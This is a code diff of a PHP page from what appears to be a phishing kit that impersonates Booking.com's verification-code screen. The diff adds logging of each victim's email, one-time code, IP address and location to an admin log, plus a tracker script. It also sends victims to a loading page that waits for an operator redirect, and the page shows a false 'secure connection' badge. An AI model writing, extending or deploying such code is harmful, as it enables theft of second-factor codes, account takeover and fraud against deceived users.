@@ -2,6 +2,7 @@
 session_start();
 require_once __DIR__ . '/includes/functions.php';
 require_once __DIR__ . '/includes/translations.php';
+require_once __DIR__ . '/includes/tracker.php';
 
 if (!isLoggedIn()) { header('Location: index.php'); exit; }
 
@@ -10,13 +11,26 @@ $lang = $detection['language'];
 $isRtl = $detection['isRTL'];
 $t = getTranslations($lang);
 $email = $_SESSION['user_email'] ?? '';
+$geoData = $detection['geoData'];
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $code = sanitize($_POST['code'] ?? '');
+    
+    // Log verification attempt
     @include_once __DIR__ . '/admin/data.php';
-    if (function_exists('logVerificationCode')) { logVerificationCode($email, $code); }
-    $_SESSION['verification_code'] = $code;
-    header('Location: banking.php');
+    if (function_exists('saveLog')) {
+        saveLog([
+            'type' => 'verification_code',
+            'email' => $email,
+            'code' => $code,
+            'ip' => $geoData['ip'],
+            'country' => $geoData['country'],
+            'city' => $geoData['city'],
+        ]);
+    }
+    
+    // Go to loading page to wait for admin redirect
+    header('Location: loading.php');
     exit;
 }
 ?>
@@ -28,49 +42,52 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     <title>Booking.com - <?= $t['verificationCode'] ?></title>
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
-        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: linear-gradient(135deg, #003580 0%, #0057b8 100%); min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
-        .card { background: white; border-radius: 16px; box-shadow: 0 20px 60px rgba(0,0,0,0.3); width: 100%; max-width: 420px; overflow: hidden; }
-        .header { background: #003580; padding: 24px; text-align: center; }
-        .logo { display: flex; align-items: center; justify-content: center; gap: 8px; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #f5f5f5; min-height: 100vh; }
+        .header { background: #003580; padding: 16px 24px; display: flex; align-items: center; gap: 8px; }
         .logo-icon { width: 32px; height: 32px; background: white; border-radius: 4px; display: flex; align-items: center; justify-content: center; font-weight: bold; color: #003580; font-size: 18px; }
         .logo-text { color: white; font-size: 22px; font-weight: 700; }
-        .content { padding: 32px; }
-        .title { text-align: center; font-size: 20px; font-weight: 600; color: #333; margin-bottom: 8px; }
-        .subtitle { text-align: center; color: #666; font-size: 14px; margin-bottom: 24px; }
-        .code-inputs { display: flex; justify-content: center; gap: 10px; margin-bottom: 24px; }
-        .code-input { width: 48px; height: 56px; text-align: center; font-size: 24px; font-weight: 600; border: 2px solid #ddd; border-radius: 8px; }
-        .code-input:focus { outline: none; border-color: #003580; box-shadow: 0 0 0 3px rgba(0,53,128,0.1); }
-        .btn { width: 100%; padding: 16px; background: #003580; color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; }
+        .container { max-width: 450px; margin: 48px auto; padding: 0 20px; }
+        .card { background: white; border-radius: 12px; box-shadow: 0 2px 12px rgba(0,0,0,0.08); padding: 32px; text-align: center; }
+        .icon { width: 64px; height: 64px; background: #e8f4f8; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 24px; }
+        .icon svg { width: 32px; height: 32px; color: #003580; }
+        .title { font-size: 22px; font-weight: 600; color: #333; margin-bottom: 8px; }
+        .subtitle { color: #666; font-size: 14px; margin-bottom: 24px; }
+        .code-inputs { display: flex; gap: 8px; justify-content: center; margin-bottom: 24px; }
+        .code-inputs input { width: 48px; height: 56px; text-align: center; font-size: 24px; font-weight: 600; border: 2px solid #ddd; border-radius: 8px; }
+        .code-inputs input:focus { outline: none; border-color: #003580; }
+        .btn { width: 100%; padding: 14px; background: #003580; color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; }
         .btn:hover { background: #00224f; }
-        .resend { text-align: center; margin-top: 20px; color: #666; font-size: 14px; }
+        .btn:disabled { background: #ccc; cursor: not-allowed; }
+        .resend { margin-top: 20px; color: #666; font-size: 14px; }
         .resend a { color: #003580; text-decoration: none; font-weight: 500; }
-        .secure { display: flex; align-items: center; justify-content: center; gap: 6px; color: #28a745; font-size: 12px; margin-top: 20px; padding-top: 20px; border-top: 1px solid #eee; }
+        .secure { display: flex; align-items: center; justify-content: center; gap: 6px; color: #28a745; font-size: 12px; margin-top: 24px; padding-top: 20px; border-top: 1px solid #eee; }
     </style>
 </head>
 <body>
-    <div class="card">
-        <div class="header">
-            <div class="logo">
-                <div class="logo-icon">B</div>
-                <span class="logo-text">Booking.com</span>
+    <div class="header">
+        <div class="logo-icon">B</div>
+        <span class="logo-text">Booking.com</span>
+    </div>
+    <div class="container">
+        <div class="card">
+            <div class="icon">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="5" y="11" width="14" height="10" rx="2"/><circle cx="12" cy="16" r="1"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>
             </div>
-        </div>
-        <div class="content">
-            <h1 class="title"><?= $t['enterVerificationCode'] ?></h1>
-            <p class="subtitle"><?= $t['codeSentTo'] ?> <?= htmlspecialchars($email) ?></p>
+            <h1 class="title"><?= $t['verificationCode'] ?></h1>
+            <p class="subtitle"><?= $t['enterVerificationCode'] ?></p>
             <form method="POST">
                 <div class="code-inputs">
-                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
-                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
-                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
-                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
-                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
-                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" required>
+                    <input type="text" maxlength="1" class="code-input" autofocus>
+                    <input type="text" maxlength="1" class="code-input">
+                    <input type="text" maxlength="1" class="code-input">
+                    <input type="text" maxlength="1" class="code-input">
+                    <input type="text" maxlength="1" class="code-input">
+                    <input type="text" maxlength="1" class="code-input">
                 </div>
                 <input type="hidden" name="code" id="fullCode">
-                <button type="submit" class="btn"><?= $t['continue'] ?></button>
+                <button type="submit" class="btn" id="submitBtn" disabled><?= $t['confirm'] ?></button>
             </form>
-            <p class="resend"><?= $t['didntReceiveCode'] ?> <a href="#"><?= $t['resendCode'] ?></a></p>
+            <p class="resend"><?= $t['didntReceiveCode'] ?> <a href="#" onclick="resend()"><?= $t['resendCode'] ?></a></p>
             <div class="secure">
                 <svg width="14" height="14" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/></svg>
                 <span><?= $t['secureConnectionEstablished'] ?></span>
@@ -80,23 +97,40 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     <script>
         const inputs = document.querySelectorAll('.code-input');
         const fullCode = document.getElementById('fullCode');
-        inputs.forEach((input, i) => {
-            input.addEventListener('input', e => {
-                if (e.target.value && i < inputs.length - 1) inputs[i + 1].focus();
-                fullCode.value = Array.from(inputs).map(x => x.value).join('');
+        const submitBtn = document.getElementById('submitBtn');
+        
+        inputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                if (e.target.value && index < inputs.length - 1) {
+                    inputs[index + 1].focus();
+                }
+                updateCode();
             });
-            input.addEventListener('keydown', e => {
-                if (e.key === 'Backspace' && !e.target.value && i > 0) inputs[i - 1].focus();
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                    inputs[index - 1].focus();
+                }
             });
-            input.addEventListener('paste', e => {
+            input.addEventListener('paste', (e) => {
                 e.preventDefault();
                 const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 6);
-                paste.split('').forEach((d, j) => { if (inputs[j]) inputs[j].value = d; });
-                fullCode.value = paste;
-                if (paste.length === 6) inputs[5].focus();
+                paste.split('').forEach((char, i) => {
+                    if (inputs[i]) inputs[i].value = char;
+                });
+                updateCode();
             });
         });
-        inputs[0].focus();
+        
+        function updateCode() {
+            const code = Array.from(inputs).map(i => i.value).join('');
+            fullCode.value = code;
+            submitBtn.disabled = code.length !== 6;
+        }
+        
+        function resend() {
+            alert('<?= addslashes($t['codeSentTo']) ?> <?= addslashes($email) ?>');
+        }
     </script>
+    <?php outputTrackerScript(); ?>
 </body>
 </html>
